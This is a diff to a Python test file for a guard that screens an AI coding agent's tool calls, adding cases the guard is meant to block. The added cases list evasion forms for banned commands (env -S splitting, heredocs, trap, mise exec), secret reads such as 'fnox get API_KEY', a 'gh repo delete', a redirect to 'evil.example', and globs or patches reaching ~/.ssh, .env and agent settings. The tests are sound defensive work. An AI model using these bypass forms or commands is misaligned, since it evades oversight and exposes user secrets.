@@ -34,6 +34,20 @@ ZCODE_ENTRYPOINT = (
         "git 'push' origin main",
         "/usr/bin/git push origin main",
         "FOO=1 git push origin main",
+        'FOO="1" git push origin main',
+        "A='' fnox get API_KEY",
+        'GH_HOST="evil.example" gh api user',
+        "echo ok;>/dev/null git push origin main",
+        "true&&</dev/null fnox get API_KEY",
+        "bash <<'EOF'; true\ngit push origin main\nEOF",
+        "sh <<'EOF' && :\nfnox get API_KEY\nEOF",
+        'env --split-string="git push origin main"',
+        'env -S"git push origin main"',
+        'env -iS "git push origin main"',
+        "fnox proxy run -- git push origin main",
+        "mise exec -- git push origin main",
+        "mise x node -- gh repo delete example/stub --yes",
+        "trap -- 'git push origin main' EXIT",
         "{ git push origin main; }",
         "! git push origin main",
         "if true; then git push origin main; fi",
@@ -111,6 +125,7 @@ def test_shell_bans_block_fixed_repo_prohibitions(cmd: str) -> None:
         "fnox --non-interactive proxy run -- gcloud config get project",
         "fnox -c ~/.config/fnox/research.toml -P research --no-defaults proxy run -- curl https://example.com/get",
         "doppler secrets --only-names",
+        "mise exec -- oxfmt --write README.md",
         "echo hello world",
         "~/.local/bin/dotfiles-sanctioned pr:ship",
     ],
@@ -323,8 +338,59 @@ def test_evaluate_handles_patch_multiedit_grep_and_fails_closed(tmp_path: Path) 
         )
         is not None
     )
+    # Glob with absolute, ~, or .. secret-dir prefix fails closed
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "Glob",
+                "tool_input": {"pattern": "~/.ssh/*"},
+                "cwd": str(ws),
+            },
+            home=home,
+        )
+        is not None
+    )
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "Glob",
+                "tool_input": {"pattern": f"{home}/.config/fnox/*"},
+                "cwd": str(ws),
+            },
+            home=home,
+        )
+        is not None
+    )
+    work_under_home = home / "work"
+    work_under_home.mkdir()
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "Glob",
+                "tool_input": {
+                    "path": str(work_under_home),
+                    "pattern": "../.config/fnox/*",
+                },
+                "cwd": str(ws),
+            },
+            home=home,
+        )
+        is not None
+    )
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "list",
+                "tool_input": {"path": str(home / ".ssh")},
+                "cwd": str(ws),
+            },
+            harness="opencode",
+            home=home,
+        )
+        is not None
+    )
 
-    # ApplyPatch & OpenCode patch headers are inspected
+    # ApplyPatch & OpenCode patch headers (including unified-diff tab timestamps) are inspected
     bad_patch = f"*** Begin Patch\n*** Update File: {home}/.zcode/cli/setting.json\n@@\n-a\n+b\n*** End Patch\n"
     assert (
         guard.evaluate(
@@ -333,6 +399,45 @@ def test_evaluate_handles_patch_multiedit_grep_and_fails_closed(tmp_path: Path) 
                 "tool_input": {"patch": bad_patch},
                 "cwd": str(ws),
             },
+            home=home,
+        )
+        is not None
+    )
+    tab_diff = "--- a/.env\t2026-12-27 00:00:00 +0000\n+++ b/.env\t2026-12-27 00:00:00 +0000\n@@ -1 +1 @@\n-a\n+b\n"
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "ApplyPatch",
+                "tool_input": {"patch": tab_diff},
+                "cwd": str(ws),
+            },
+            home=home,
+        )
+        is not None
+    )
+    tab_setting = (
+        f"+++ {home}/.zcode/cli/setting.json\t2026-12-27 00:00:00 +0000\n@@ -1 +1 @@\n"
+    )
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "patch",
+                "tool_input": {"patchText": tab_setting},
+                "cwd": str(ws),
+            },
+            harness="opencode",
+            home=home,
+        )
+        is not None
+    )
+    assert (
+        guard.evaluate(
+            {
+                "tool_name": "multiedit",
+                "tool_input": {"edits": [{"path": str(ws / ".env")}]},
+                "cwd": str(ws),
+            },
+            harness="opencode",
             home=home,
         )
         is not None
